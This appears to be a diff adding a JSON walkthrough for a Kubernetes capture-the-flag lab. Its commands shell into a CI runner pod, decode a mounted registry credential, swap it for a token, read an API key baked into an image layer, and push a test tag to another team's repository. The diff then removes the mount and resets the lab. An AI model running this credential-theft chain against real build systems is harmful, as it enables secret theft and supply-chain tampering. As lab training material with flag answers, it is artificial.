@@ -1,0 +1,42 @@
+[
+  {
+    "title": "Check you are on the lab cluster",
+    "cmd": "kubectl config current-context",
+    "explain": "Must print `kind-seclab`. If it prints anything else (or an error), run `export KUBECONFIG=\"$PWD/.lab/kubeconfig-local\"` from the project folder first; every new terminal needs this again."
+  },
+  {
+    "title": "Check the scenario and the runner's rights",
+    "cmd": "kubectl -n ci-runners get deploy runner\nkubectl auth can-i --list -n ci-runners --as=system:serviceaccount:ci-runners:gitlab-runner | grep -E 'pods|secrets'",
+    "explain": "If `runner` is missing or not ready, run `./setup.sh --scenario k8s-15-ci-cd-runners-and-kaniko`. If `kubectl exec` later shows no `/kaniko/.docker`, the fix from an earlier run is still applied — reset the same way."
+  },
+  {
+    "title": "Optional: the normal kaniko build",
+    "cmd": "kubectl -n ci-runners delete pod kaniko-build --ignore-not-found\nkubectl apply -f lab/scenarios/k8s-15-ci-cd-runners-and-kaniko/kaniko-build.yaml\nkubectl -n ci-runners wait --for=jsonpath='{.status.phase}'=Succeeded pod/kaniko-build --timeout=180s",
+    "explain": "Shows the legitimate use of the credential (root, but not privileged). Not needed for the flag; run it from the project folder because of the relative path."
+  },
+  {
+    "title": "Shell into the job pod and decode the credential",
+    "cmd": "kubectl -n ci-runners exec -it deploy/runner -- sh\nAUTH=$(sed 's/.*\"auth\":\"\\([^\"]*\\)\".*/\\1/' $DOCKER_CONFIG/config.json)\nCREDS=$(echo \"$AUTH\" | base64 -d); echo \"${CREDS%%:*}\"",
+    "explain": "Prints the username `ci-robot`. Stay in this shell for the next two steps: `AUTH`, `CREDS`, `R`, `TOKEN` and `MT` only exist inside it, and `exit` loses them."
+  },
+  {
+    "title": "Swap the robot credential for a registry token",
+    "cmd": "R=http://gitea.platform.svc.cluster.local:3000\nTOKEN=$(curl -s -u \"$CREDS\" \"$R/v2/token?service=container_registry&scope=repository:ci-release/payments-api:pull,push\" | sed 's/.*\"token\":\"\\([^\"]*\\)\".*/\\1/')\ncurl -s -H \"Authorization: Bearer $TOKEN\" $R/v2/ci-release/payments-api/tags/list; echo",
+    "explain": "`{\"name\":\"ci-release/payments-api\",\"tags\":[\"1.4.2\"]}` means the token works. A 401 or `UNAUTHORIZED` means `$CREDS` is empty (you left the shell) — redo the previous step."
+  },
+  {
+    "title": "Pull the layer and read the baked-in key",
+    "cmd": "MT=application/vnd.docker.distribution.manifest.v2+json\ncurl -s -H \"Authorization: Bearer $TOKEN\" -H \"Accept: $MT\" $R/v2/ci-release/payments-api/manifests/1.4.2 > /tmp/manifest.json\nLAYER=$(grep -o 'sha256:[a-f0-9]*' /tmp/manifest.json | tail -1)\ncurl -sL -H \"Authorization: Bearer $TOKEN\" $R/v2/ci-release/payments-api/blobs/$LAYER | tar -xzO app/config/prod.env 2>/dev/null | grep PAYMENTS_API_KEY",
+    "explain": "Submit the CSL{...} part after `PAYMENTS_API_KEY=`. If nothing prints, check that `/tmp/manifest.json` is a manifest and not an error (the `Accept` header is required) — the config file is in the last layer."
+  },
+  {
+    "title": "Prove write access with a clearly named tag, then leave",
+    "cmd": "curl -s -o /dev/null -w '%{http_code}\\n' -X PUT -H \"Authorization: Bearer $TOKEN\" -H \"Content-Type: $MT\" --data-binary @/tmp/manifest.json $R/v2/ci-release/payments-api/manifests/1.4.2-pentest\nexit",
+    "explain": "`201` proves the frontend job's credential can push to another team's release project. Never overwrite `1.4.2` itself."
+  },
+  {
+    "title": "Fix, verify, reset",
+    "cmd": "kubectl -n ci-runners patch deploy runner --type=json -p '[{\"op\":\"remove\",\"path\":\"/spec/template/spec/containers/0/volumeMounts\"},{\"op\":\"remove\",\"path\":\"/spec/template/spec/volumes\"}]'\nkubectl -n ci-runners rollout status deploy/runner --timeout=90s\nkubectl -n ci-runners exec deploy/runner -- ls /kaniko/.docker/config.json\n./setup.sh --scenario k8s-15-ci-cd-runners-and-kaniko",
+    "explain": "`No such file or directory` confirms the fix; the reset puts the vulnerable runner back and removes your `1.4.2-pentest` tag. In the report also recommend rotating the exposed robot secret."
+  }
+]
